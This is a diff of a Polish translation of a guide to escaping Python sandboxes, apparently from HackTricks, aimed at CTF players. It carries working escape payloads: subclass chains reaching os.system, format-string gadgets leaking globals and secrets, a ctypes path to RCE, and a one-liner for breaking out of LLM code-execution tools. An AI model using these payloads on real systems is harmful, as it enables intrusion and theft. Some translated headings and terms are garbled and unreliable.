 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Wyszukiwanie załadowanych niebezpiecznych bibliotek
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Wyszukiwanie załadowanych niebezpiecznych bibliotek
 
-Na przykład, wiedząc, że za pomocą biblioteki **`sys`** można **importować dowolne biblioteki**, możesz wyszukać wszystkie **załadowane moduły, które zaimportowały `sys`**:
+Na przykład, wiedząc, że biblioteka **`sys`** umożliwia **importowanie dowolnych bibliotek**, możesz wyszukać wszystkie **załadowane moduły, które zaimportowały w sobie sys**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
-Jest ich wiele, a **potrzebujemy tylko jednego**, aby wykonywać polecenia:
+Jest ich wiele, a **potrzebujemy tylko jednego** , by wykonywać polecenia:
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-Możemy zrobić to samo z **innymi bibliotekami**, o których wiemy, że można ich użyć do **wykonywania poleceń**:
+To samo możemy zrobić z **innymi bibliotekami** , o których wiemy, że można ich użyć do **wykonywania poleceń**:
 
 ```python
 #os
@@ -634,7 +634,7 @@ Możemy zrobić to samo z **innymi bibliotekami**, o których wiemy, że można 
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Co więcej, moglibyśmy nawet sprawdzić, które moduły ładują złośliwe biblioteki:
+Co więcej, możemy nawet wyszukać moduły, które ładują złośliwe biblioteki:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Co więcej, jeśli uważasz, że **inne biblioteki** mogą **wywoływać funkcje w celu wykonywania poleceń**, możemy również **filtrować według nazw funkcji** w tych potencjalnych bibliotekach:
+Co więcej, jeśli uważasz, że **inne biblioteki** mogą umożliwiać **wywoływanie funkcji wykonujących polecenia**, możemy również **filtrować według nazw funkcji** wśród potencjalnych bibliotek:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Rekursywne wyszukiwanie Builtins, Globals...
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Rekurencyjne wyszukiwanie wbudowanych elementów i zmiennych globalnych...
 
 > [!WARNING]
-> To jest po prostu **świetne**. Jeśli **szukasz obiektu takiego jak globals, builtins, open lub czegokolwiek innego**, użyj tego skryptu, aby **rekursywnie znaleźć miejsca, w których można znaleźć ten obiekt.**
+> To po prostu **niesamowite**. Jeśli **szukasz obiektu takiego jak globals, builtins, open lub dowolnego innego** , użyj tego skryptu, aby **rekurencyjnie znaleźć miejsca, w których można znaleźć ten obiekt.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-You can check the output of this script on this page:
+Wynik działania tego skryptu możesz sprawdzić na tej stronie:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## <span class="translation-source-anchor" id="python-format-string"></span>Łańcuch formatujący Pythona
 
-Jeśli **wyślesz** do Pythona **ciąg znaków**, który będzie **formatowany**, możesz użyć `{}`, aby uzyskać dostęp do **wewnętrznych informacji Pythona**. Możesz na przykład użyć wcześniejszych przykładów, aby uzyskać dostęp do globals lub builtins.<sup>[[14]](#references)</sup>
+Jeśli **przekażesz** do Pythona **ciąg znaków** , który będzie **formatowany**, możesz użyć `{}`, aby uzyskać dostęp do **wewnętrznych informacji Pythona.** Na przykład możesz użyć poprzednich przykładów, aby uzyskać dostęp do zmiennych globalnych lub wbudowanych.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Zauważ, że do **atrybutów można uzyskać dostęp** w zwykły sposób, używając **kropki**, np. `people_obj.__init__`, a do **elementu słownika** — używając **nawiasów** bez cudzysłowów: `__globals__[CONFIG]`
+Zwróć uwagę, że możesz w zwykły sposób **uzyskiwać dostęp do atrybutów** za pomocą **kropki** , na przykład `people_obj.__init__`, a do **elementów słownika** za pomocą **nawiasów** , bez cudzysłowów: `__globals__[CONFIG]`
 
-Zwróć też uwagę, że możesz użyć `.__dict__`, aby wyliczyć elementy obiektu: `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+Zauważ też, że możesz użyć `.__dict__`, aby wyliczyć elementy obiektu `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Inną interesującą cechą ciągów formatujących jest możliwość **wywoływania** funkcji **`str`**, **`repr`** i **`ascii`** na wskazanym obiekcie poprzez dodanie odpowiednio **`!s`**, **`!r`**, **`!a`**:
+Inną interesującą cechą ciągów formatujących jest możliwość **wykonywania** **funkcji** **`str`**, **`repr`** i **`ascii`** dla wskazanego obiektu przez dodanie odpowiednio **`!s`**, **`!r`**, **`!a`** :
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Ponadto w klasach można **zaimplementować nowe formatery**:
+Ponadto możliwe jest **kodowanie nowych formatterów** w klasach:
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**Więcej przykładów** dotyczących **formatowania** **stringów** można znaleźć na stronie [**https://pyformat.info/**](https://pyformat.info)
+**Więcej przykładów** dotyczących **format** **string** znajdziesz w [**https://pyformat.info/**](https://pyformat.info)
 
 > [!CAUTION]
-> Sprawdź również następującą stronę z gadżetami, które będą **odczytywać poufne informacje z wewnętrznych obiektów Pythona**:
+> Sprawdź też następującą stronę, gdzie znajdziesz gadżety, które **odczytują poufne informacje z wewnętrznych obiektów Pythona**:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Payloady ujawniające poufne informacje
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Ładunki ujawniające poufne informacje
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### Obejście LLM Jails
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>Obejście zabezpieczeń LLM
 
-Z [tego źródła](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
+Stąd: [tutaj](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Od formatu do RCE przez ładowanie bibliotek
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Od formatowania do RCE przez ładowanie bibliotek
 
-Jak wynika z [**writeupu zadania TypeMonkey**](https://corgi.rip/posts/buckeye-writeups/), można załadować dowolne biblioteki z dysku, wykorzystując podatność format string w Pythonie.<sup>[[13]](#references)</sup>
+Zgodnie z [**wyzwaniem TypeMonkey z tego opracowania**](https://corgi.rip/posts/buckeye-writeups/) możliwe jest ładowanie dowolnych bibliotek z dysku poprzez wykorzystanie podatności na wstrzyknięcie do ciągu formatującego w Pythonie.<sup>[[13]](#references)</sup>
 
-Przypomnienie: za każdym razem, gdy w Pythonie wykonywana jest jakaś operacja, wywoływana jest pewna funkcja. Na przykład `2*3` wykona **`(2).mul(3)`**, a **`{'a':'b'}['a']`** będzie równoznaczne z **`{'a':'b'}.__getitem__('a')`**.
+Przypomnijmy, że za każdym razem, gdy w Pythonie wykonywana jest jakaś operacja, uruchamiana jest jakaś funkcja. Na przykład `2*3` spowoduje wykonanie **`(2).mul(3)`** , a **`{'a':'b'}['a']`** zostanie przetworzone jako **`{'a':'b'}.__getitem__('a')`**.
 
-Więcej przykładów znajdziesz w sekcji [**Wykonywanie kodu Python bez wywołań**](#python-execution-without-calls).
+Więcej takich przykładów znajdziesz w sekcji [**Wykonywanie kodu Pythona bez wywołań**](#python-execution-without-calls).
 
-Podatność format string w Pythonie nie pozwala na wykonanie funkcji (nie można używać nawiasów), więc nie da się uzyskać RCE w sposób taki jak `'{0.system("/bin/sh")}'.format(os)`.\
-Można jednak użyć `[]`. Dlatego jeśli popularna biblioteka Python ma metodę **`__getitem__`** lub **`__getattr__`**, która wykonuje dowolny kod, można ją wykorzystać do uzyskania RCE.
+Podatność w ciągu formatującym Pythona nie pozwala na wywoływanie funkcji (nie można używać nawiasów), więc nie da się uzyskać RCE w taki sposób jak `'{0.system("/bin/sh")}'.format(os)`.\
+Można jednak użyć `[]`. Dlatego jeśli popularna biblioteka Pythona zawiera metodę **`__getitem__`** lub **`__getattr__`** , która wykonuje dowolny kod, można ją wykorzystać do uzyskania RCE.
 
-Szukając takiego gadżetu w Pythonie, autor writeupu proponuje użyć tego [**zapytania do wyszukiwarki GitHub**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Znalazł tam [ten przykład](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
+Szukając takiego gadżetu w Pythonie, autor opracowania proponuje to zapytanie wyszukiwania w serwisie [**GitHub**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Znalazł tam to [rozwiązanie](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Ten gadget umożliwia **załadowanie biblioteki z dysku**. Dlatego trzeba jakoś **zapisać lub przesłać bibliotekę, którą chcemy załadować**, poprawnie skompilowaną na atakowany serwer.
+Ten gadżet umożliwia **ładowanie biblioteki z dysku**. Dlatego trzeba jakoś **zapisać lub przesłać bibliotekę do załadowania** na zaatakowany serwer, poprawnie ją skompilowawszy.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-Wyzwanie wykorzystuje inną podatność serwera, która pozwala tworzyć dowolne pliki na dysku serwera.
+Wyzwanie wykorzystuje w rzeczywistości inną lukę w serwerze, która umożliwia tworzenie dowolnych plików na jego dysku.
 
-## Analiza obiektów Python
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Analiza obiektów Pythona
 
 > [!TIP]
-> Jeśli chcesz dogłębnie **poznać** **bytecode Pythona**, przeczytaj ten **świetny** artykuł na ten temat: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Jeśli chcesz dogłębnie **poznać** **kod bajtowy Pythona** , przeczytaj ten **świetny** wpis na ten temat: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-W niektórych CTF-ach możesz otrzymać nazwę **niestandardowej funkcji, w której znajduje się flaga**, i musisz sprawdzić **wnętrze** tej **funkcji**, aby ją wydobyć.
+W niektórych CTF-ach możesz otrzymać nazwę **własnej funkcji, w której znajduje się flaga** , i musisz zajrzeć do **wnętrza** **funkcji** , aby ją wydobyć.
 
-Oto funkcja do sprawdzenia:
+Oto funkcja do zbadania:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>katalog
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>zmienne globalne
 
-`__globals__` and `func_globals` (to samo) uzyskują dostęp do środowiska globalnego. W przykładzie możesz zobaczyć zaimportowane moduły, zmienne globalne i przypisane im wartości:
+`__globals__` i `func_globals` (to samo) pobierają środowisko globalne. W przykładzie widać zaimportowane moduły, zmienne globalne oraz przypisane im wartości:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Zobacz tutaj więcej miejsc, w których można uzyskać globals**](#globals-and-locals)
+[**Zobacz tutaj inne miejsca, z których można pobrać zmienne globalne**](#globals-and-locals)
 
-### **Uzyskiwanie dostępu do kodu funkcji**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**Dostęp do kodu funkcji**
 
-**`__code__`** i `func_code`: Możesz **uzyskać dostęp do** tego **atrybutu** funkcji, aby **otrzymać obiekt kodu** funkcji.
+**`__code__`** i `func_code`: Możesz uzyskać **dostęp** do tego **atrybutu** funkcji, aby **pobrać obiekt kodu** funkcji.
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Uzyskiwanie informacji o kodzie
+### <span class="translation-source-anchor" id="getting-code-information"></span>Pobieranie informacji o kodzie
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Dezasemblacja funkcji**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Deasemblacja funkcji**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Zauważ, że **jeśli nie możesz zaimportować `dis` w python sandbox**, możesz uzyskać **bytecode** funkcji (`get_flag.func_code.co_code`) i **zdeasemblować** go lokalnie. Nie zobaczysz zawartości ładowanych zmiennych (`LOAD_CONST`), ale możesz ją odgadnąć na podstawie (`get_flag.func_code.co_consts`), ponieważ `LOAD_CONST` również podaje offset ładowanej zmiennej.
+Zauważ, że **jeśli nie możesz zaimportować `dis` w piaskownicy Pythona** , możesz pobrać **kod bajtowy** funkcji (`get_flag.func_code.co_code`) i **zdeasemblować** go lokalnie. Nie zobaczysz wartości ładowanych zmiennych (`LOAD_CONST`), ale możesz je odgadnąć na podstawie (`get_flag.func_code.co_consts`), ponieważ `LOAD_CONST` wskazuje również przesunięcie ładowanej zmiennej.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Kompilowanie Python
+## <span class="translation-source-anchor" id="compiling-python"></span>Kompilowanie Pythona
 
-Teraz wyobraźmy sobie, że w jakiś sposób możesz **zrzucić informacje o funkcji, której nie możesz wykonać**, ale **musisz** ją **wykonać**.\
-Jak w poniższym przykładzie, **masz dostęp do obiektu kodu** tej funkcji, ale samo odczytanie kodu po deasemblacji **nie pozwala ci obliczyć flagi** (_wyobraź sobie bardziej złożoną funkcję `calc_flag`_).<sup>[[3]](#references)</sup>
+Wyobraźmy sobie teraz, że możesz w jakiś sposób **zrzucić informacje o funkcji, której nie możesz wykonać** , ale **musisz** ją **wykonać** .\
+Podobnie jak w poniższym przykładzie, **możesz uzyskać dostęp do obiektu kodu** tej funkcji, ale na podstawie samej deasemblacji **nie wiesz, jak obliczyć flagę** (_wyobraź sobie bardziej złożoną funkcję `calc_flag`_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Tworzenie obiektu code
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Tworzenie obiektu kodu
 
-Przede wszystkim musimy wiedzieć **jak utworzyć i wykonać obiekt code**, aby móc utworzyć taki obiekt i wykonać naszą funkcję leaked:
+Przede wszystkim musimy wiedzieć, **jak utworzyć i wykonać obiekt kodu** , aby móc utworzyć obiekt, który wykona wykradzioną funkcję:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> W zależności od wersji Pythona **parametry** `code_type` mogą występować w **innej kolejności**. Najlepszym sposobem na sprawdzenie kolejności parametrów w używanej wersji Pythona jest uruchomienie:
+> W zależności od wersji Pythona **parametry** `code_type` mogą występować w **innej kolejności**. Najlepiej sprawdzić kolejność parametrów w używanej wersji Pythona, uruchamiając:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Odtwarzanie leaked function
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Odtwarzanie wykradzionej funkcji
 
 > [!WARNING]
-> W poniższym przykładzie pobierzemy wszystkie dane potrzebne do odtworzenia funkcji bezpośrednio z obiektu kodu funkcji. W **rzeczywistym przykładzie** wszystkie **wartości** potrzebne do wykonania funkcji `code_type` będą tym, co **będziesz musiał wyciec**.
+> W poniższym przykładzie pobierzemy wszystkie dane potrzebne do odtworzenia funkcji bezpośrednio z obiektu kodu funkcji. W **rzeczywistym przykładzie** wszystkie **wartości** potrzebne do wykonania funkcji **`code_type`** to te, które **musisz ujawnić**.
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Omijanie zabezpieczeń
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Omijanie zabezpieczeń
 
-W poprzednich przykładach na początku tego wpisu możesz zobaczyć, **jak wykonać dowolny kod Pythona za pomocą funkcji `compile`**. Jest to interesujące, ponieważ można **wykonać całe skrypty** z pętlami i wszystkim innym w **jednej linijce** (i moglibyśmy zrobić to samo za pomocą **`exec`**).\
-W każdym razie czasami przydatne może być **utworzenie** **skompilowanego obiektu** na lokalnej maszynie i wykonanie go na **maszynie CTF** (na przykład dlatego, że nie mamy funkcji `compile` w CTF).
+W poprzednich przykładach na początku tego wpisu widać, **jak wykonać dowolny kod Pythona za pomocą funkcji `compile`**. To interesujące, ponieważ można **wykonywać całe skrypty** z pętlami i wszystkim innym w **jednej linijce** (i to samo można zrobić za pomocą **`exec`**).\
+Czasami przydatne może być **utworzenie** **skompilowanego obiektu** na lokalnym komputerze i wykonanie go na **maszynie CTF** (na przykład dlatego, że w CTF nie mamy funkcji `compiled`).
 
-Na przykład skompilujmy i ręcznie wykonajmy funkcję, która odczytuje _./poc.py_:
+Na przykład skompilujmy i wykonajmy ręcznie funkcję, która odczytuje _./poc.py_:
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-Jeśli nie masz dostępu do `eval` ani `exec`, możesz utworzyć **zwykłą funkcję**, ale bezpośrednie wywołanie jej zwykle kończy się błędem: _constructor not accessible in restricted mode_. Dlatego potrzebujesz **funkcji spoza ograniczonego środowiska, która wywoła tę funkcję.**
+Jeśli nie możesz uzyskać dostępu do `eval` ani `exec`, możesz utworzyć **odpowiednią funkcję**, ale jej bezpośrednie wywołanie zwykle zakończy się błędem: _konstruktor niedostępny w trybie ograniczonym_. Potrzebujesz więc **funkcji spoza ograniczonego środowiska, która wywoła tę funkcję.**
 
 ```python
 #Compile a regular print
@@ -1215,23 +1215,23 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Dekompilowanie skompilowanego kodu Python
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Dekompilowanie skompilowanego Pythona
 
-Za pomocą narzędzi takich jak [**https://www.decompiler.com/**](https://www.decompiler.com) można **dekompilować** skompilowany kod Python.
+Za pomocą narzędzi takich jak [**https://www.decompiler.com/**](https://www.decompiler.com) można **dekompilować** podany skompilowany kod Pythona.
 
-**Zobacz ten samouczek**:
+**Zapoznaj się z tym samouczkiem**:
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Różne zagadnienia dotyczące Python
+## <span class="translation-source-anchor" id="misc-python"></span>Różne zagadnienia dotyczące Pythona
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Sprawdź warunek
 
-Python uruchomiony z optymalizacjami za pomocą parametru `-O` usunie instrukcje assert i cały kod warunkowy zależny od wartości **debug**.\
-Dlatego kontrole takie jak poniższa:<sup>[[6]](#references)</sup>
+Kod Pythona uruchamiany z optymalizacjami za pomocą parametru `-O` pomija instrukcje assert i każdy kod zależny od wartości **debug**.\
+W związku z tym kontrole takie jak poniższa:<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,27 +1242,27 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-zostanie ominięty
+zostaną pominięte
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Ucieczka z Python sandboxa - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Ucieczka z Python sandboxa (write-up z kwalifikacji NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Ucieczka z Python 'sandboxa'](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [2] [Ucieczka z piaskownicy Pythona — CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Ucieczka z piaskownicy Pythona (relacja z kwalifikacji NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Ucieczka z „piaskownicy” Pythona](https://gynvael.coldwind.pl/n/python_sandbox_escape)
 - [5] [Eval naprawdę jest niebezpieczne](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Jak asercje mogą umożliwić atak](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (RCE przez ewaluację wyrażeń w ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC i write-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – wykorzystanie CVE-2023-33733 w xhtml2pdf/ReportLab do uzyskania RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – RCE w Mirth Connect XStream, łamanie hashy Mirth i eskalacja uprawnień przez ewaluację f-stringów Flask](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: write-upy autorów (po angielsku)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Anatomia LLM RCE - blog CyberArk Threat Research](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [BuckeyeCTF 2024: write-upy autorów](https://corgi.rip/posts/buckeye-writeups/)
+- [6] [Jak asercje mogą doprowadzić do włamania](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733 (zdalne wykonanie kodu przy ewaluacji wyrażeń w ReportLab rl_safe_eval) — NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733: PoC i opis](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) — wykorzystanie luki CVE-2023-33733 w xhtml2pdf/ReportLab w celu uzyskania zdalnego wykonania kodu](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter — zdalne wykonanie kodu w Mirth Connect przez XStream, łamanie hashy Mirth oraz eskalacja uprawnień przez ewaluację f-stringów Flaska](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 Quals: opisy rozwiązań autorów (angielski)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Anatomia RCE w LLM — blog CyberArk Threat Research](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [BuckeyeCTF 2024: opisy rozwiązań autorów](https://corgi.rip/posts/buckeye-writeups/)
 - [14] [GeeksforGeeks – podatność w str.format() w Pythonie](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [15] [ur4ndom – GCTF 2022: Skrzynka z drzewem](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
 - [16] [checkoway.net - Rozważania - Pickle](https://checkoway.net/musings/pickle)
-- [17] [Przełamywanie Python sandboxa AWS MCP](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [17] [Przełamywanie piaskownicy AWS MCP w Pythonie](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
 - [18] [PEP 634 - Dopasowywanie wzorców strukturalnych: specyfikacja](https://peps.python.org/pep-0634/#class-patterns)
